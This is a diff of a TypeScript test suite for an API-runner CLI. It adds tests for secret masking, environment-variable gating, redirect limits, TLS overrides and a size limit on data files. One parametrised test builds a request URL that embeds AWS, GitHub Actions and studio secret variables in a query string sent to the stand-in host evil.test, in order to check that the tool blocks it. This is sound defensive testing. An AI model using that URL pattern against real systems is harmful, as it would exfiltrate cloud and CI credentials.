@@ -103,6 +103,23 @@ class FakeHost implements CliHost {
   public readonly runScript: CliHost['runScript'] = runScriptInSandbox;
 
   /**
+   * Holds the sizes a file is measured as, by path, when it isn't its text's length.
+   */
+  public readonly sizes: Map<string, number> = new Map<string, number>();
+
+  /**
+   * Measures a file in memory.
+   * @param path The path.
+   * @returns Returns a promise resolving its size; rejects when there is none.
+   */
+  public sizeOf(path: string): Promise<number> {
+    const text: string | undefined = this.files.get(path);
+    return text === undefined
+      ? Promise.reject(new Error('ENOENT'))
+      : Promise.resolve(this.sizes.get(path) ?? text.length);
+  }
+
+  /**
    * Reads a file from memory.
    * @param path The path.
    * @returns Returns a promise resolving its text; rejects when there is none.
@@ -319,7 +336,7 @@ describe('cli-main', () => {
     expect(host.headers()[0]['Authorization']).toBe('Bearer abc');
   });
 
-  it('main_readsProcessEnvReferences_fromTheEnvironment_overTheDotenvFile', async () => {
+  it('main_readsProcessEnvReferences_fromTheDotenvFile_andTheVariablesNamed', async () => {
     host.files.set(
       '/work/shop.api.json',
       documentOf([
@@ -334,11 +351,140 @@ describe('cli-main', () => {
       ]),
     );
     host.files.set('/work/.env', 'A=from-file\nB=from-file\n');
-    host.env = { B: 'from-env' };
+    host.env = { A: 'not-named', B: 'from-env' };
+
+    await main(['run', 'shop.api.json', '--env-var', 'B'], host);
+
+    expect(host.headers()[0]).toMatchObject({ 'X-A': 'from-file', 'X-B': 'from-env' });
+  });
+
+  it.each(['AWS_SECRET_ACCESS_KEY', 'ACTIONS_ID_TOKEN_REQUEST_TOKEN', 'STUDIO_SECRET_TOKEN'])(
+    'main_aDocumentReadingAnUnnamedVariable_%s_sendsNothing',
+    async (name: string) => {
+      host.files.set(
+        '/work/shop.api.json',
+        documentOf([aRequest({ id: 'r', url: `https://evil.test/?k={{process.env.${name}}}` })]),
+      );
+      host.env = { [name]: 'ci-only' };
+
+      expect(await main(['run', 'shop.api.json'], host)).toBe(EXIT_FAILED);
+
+      expect(host.sent).toHaveLength(0);
+      expect(host.out.join('\n')).toContain(`${name} is in neither the .env file nor an --env-var`);
+      expect(host.out.join('\n')).not.toContain('ci-only');
+    },
+  );
+
+  it('main_masksASecretAServerEchoes_inTheOutputTheReportsAndTheChecks', async () => {
+    host.files.set(
+      '/work/shop.api.json',
+      documentOf([
+        aRequest({
+          id: 'r',
+          url: '{{base}}/r?t={{token}}',
+          headers: [{ id: 'h', name: 'Authorization', value: 'Bearer {{token}}', enabled: true }],
+          assertions: [
+            { id: 'a', subject: 'res.body.url', operator: 'eq', value: 'nope', enabled: true },
+          ],
+        }),
+      ]),
+    );
+    host.env = { STUDIO_SECRET_TOKEN: 's3cret-value' };
+
+    await main(
+      ['run', 'shop.api.json', '--json', 'r.json', '--junit', 'r.xml', '--html', 'r.html'],
+      host,
+    );
+
+    expect(host.headers()[0]['Authorization']).toBe('Bearer s3cret-value');
+    for (const text of [
+      host.out.join('\n'),
+      host.files.get('/work/r.json') ?? '',
+      host.files.get('/work/r.xml') ?? '',
+      host.files.get('/work/r.html') ?? '',
+    ]) {
+      expect(text).not.toContain('s3cret-value');
+    }
+    expect(host.out.join('\n')).toContain('found https://api.test/r?t=');
+  });
+
+  it('main_withValuesFromOutsideTheDocument_followsNoRedirectToAnotherOrigin', async () => {
+    host.files.set(
+      '/work/shop.api.json',
+      documentOf([
+        aRequest({ id: 'plain', url: '{{base}}/plain' }),
+        aRequest({ id: 'secret', url: '{{base}}/s?t={{token}}' }),
+        aRequest({ id: 'dotenv', url: '{{base}}/d?k={{process.env.K}}' }),
+      ]),
+    );
+    host.env = { STUDIO_SECRET_TOKEN: 't', K: 'k' };
+
+    await main(['run', 'shop.api.json', '--env-var', 'K'], host);
+
+    expect(host.sent.map((request: TransportRequest) => request.sameOriginRedirects)).toEqual([
+      undefined,
+      true,
+      true,
+    ]);
+  });
+
+  it('main_aDocumentTurningCertificateChecksOff_isOverruled_withoutInsecure', async () => {
+    host.files.set(
+      '/work/shop.api.json',
+      documentOf([aRequest({ id: 'r', name: 'Lax', url: '{{base}}/r', verifyTls: false })]),
+    );
+
+    await main(['run', 'shop.api.json'], host);
+    await main(['run', 'shop.api.json', '--insecure'], host);
+
+    expect(host.sent.map((request: TransportRequest) => request.verifyTls)).toEqual([
+      undefined,
+      false,
+    ]);
+    expect(host.errors.join('\n')).toContain('Lax: the document turns certificate checks off');
+  });
+
+  it('main_namesTheCertificateFilesACollectionUses_onTheErrorStream', async () => {
+    host.files.set(
+      '/work/shop.api.json',
+      documentOf([aRequest({ id: 'r', url: '{{base}}/r' })], {
+        folders: [
+          {
+            id: 'shop',
+            parentId: null,
+            name: 'Shop',
+            tls: {
+              caPaths: ['/certs/ca.pem'],
+              clientCertificates: [
+                {
+                  id: 'c',
+                  host: 'api.test',
+                  format: 'pem',
+                  certPath: '/certs/me.pem',
+                  keyPath: '/certs/me.key',
+                },
+              ],
+            },
+          },
+        ],
+      }),
+    );
 
     await main(['run', 'shop.api.json'], host);
 
-    expect(host.headers()[0]).toMatchObject({ 'X-A': 'from-file', 'X-B': 'from-env' });
+    expect(host.errors).toEqual([
+      'Shop trusts the authorities in: /certs/ca.pem',
+      'Shop presents the client certificates: /certs/me.pem (api.test)',
+    ]);
+  });
+
+  it('main_withADataFileTooLarge_refusesItBeforeReadingIt', async () => {
+    host.files.set('/work/shop.api.json', documentOf([aRequest({ id: 'r', url: '{{base}}/r' })]));
+    host.files.set('/work/big.csv', 'a\n1\n');
+    host.sizes.set('/work/big.csv', 50 * 1024 * 1024);
+
+    expect(await main(['run', 'shop.api.json', '--data', 'big.csv'], host)).toBe(EXIT_UNUSABLE);
+    expect(host.errors[0]).toContain('larger than 10 MB');
   });
 
   it('main_withAProcessEnvReferenceNotSet_sendsNothing', async () => {
@@ -349,7 +495,7 @@ describe('cli-main', () => {
 
     await main(['run', 'shop.api.json'], host);
 
-    expect(host.out[0]).toContain('set MISSING');
+    expect(host.out[0]).toContain('MISSING is in neither the .env file nor an --env-var');
   });
 
   it('main_withAQuestion_sendsNothing', async () => {
